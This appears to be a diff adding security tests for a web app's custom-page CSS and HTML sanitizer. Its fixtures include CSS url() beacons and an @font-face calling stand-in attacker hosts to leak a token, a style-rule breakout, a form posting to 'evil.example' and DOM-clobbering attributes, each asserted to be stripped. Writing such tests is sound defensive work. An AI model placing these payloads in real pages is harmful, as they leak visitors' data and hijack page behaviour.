@@ -1,5 +1,10 @@
 import { describe, expect, it } from 'vitest';
-import { parseCustomPageSource, sanitizeCustomPageCss } from '@/utils/custom-page-source.js';
+import {
+  parseCustomPageSource,
+  renderCustomPageHtml,
+  sanitizeCustomPageCss,
+  scopeCustomPageCss,
+} from '@/utils/custom-page-source.js';
 
 describe('parseCustomPageSource', () => {
   it('extracts body and style from full html document', () => {
@@ -45,5 +50,38 @@ describe('parseCustomPageSource', () => {
     expect(cleaned).not.toMatch(/behavior\s*:/i);
     expect(cleaned).not.toMatch(/-moz-binding\s*:/i);
     expect(cleaned).toContain('color: #111;');
+  });
+
+  it('blocks external network url() beacons and @font-face in custom CSS and wraps with @scope', () => {
+    const css = [
+      '@font-face { font-family: Evil; src: url("https://evil.example/leak.woff2"); }',
+      '.leak { background-image: url("https://attacker.example/collect?token=1"); }',
+      '.local { background-image: url("/icons/logo.png"); }',
+      '.inline-img { background-image: url("data:image/png;base64,AAAA"); }',
+      '} body { background: red; }',
+    ].join('\n');
+
+    const cleaned = sanitizeCustomPageCss(css);
+    expect(cleaned).not.toContain('@font-face');
+    expect(cleaned).not.toContain('attacker.example');
+    expect(cleaned).toContain('url("/icons/logo.png")');
+    expect(cleaned).toContain('url("data:image/png;base64,AAAA")');
+
+    const scoped = scopeCustomPageCss(css, '.custom-public-renderer');
+    expect(scoped.startsWith('@scope (.custom-public-renderer) {')).toBe(true);
+    expect(scoped.endsWith('}')).toBe(true);
+  });
+
+  it('preserves literal $ sequences in renderCustomPageHtml textVars and strips forms/inputs/dom-clobbering', () => {
+    const html =
+      '<h1>{{ title }}</h1><form action="https://evil.example"><input name="x"></form><a id="location" name="body" href="https://example.com" target="other">link</a>{{ profiles }}';
+    const out = renderCustomPageHtml(html, { title: 'Price $& $$ $1' });
+    expect(out).toContain('Price $&amp; $$ $1');
+    expect(out).not.toContain('<form');
+    expect(out).not.toContain('<input');
+    expect(out).toContain('id="user-content-location"');
+    expect(out).not.toContain('name="body"');
+    expect(out).toContain('rel="noopener noreferrer"');
+    expect(out).toContain('data-slot="profiles"');
   });
 });
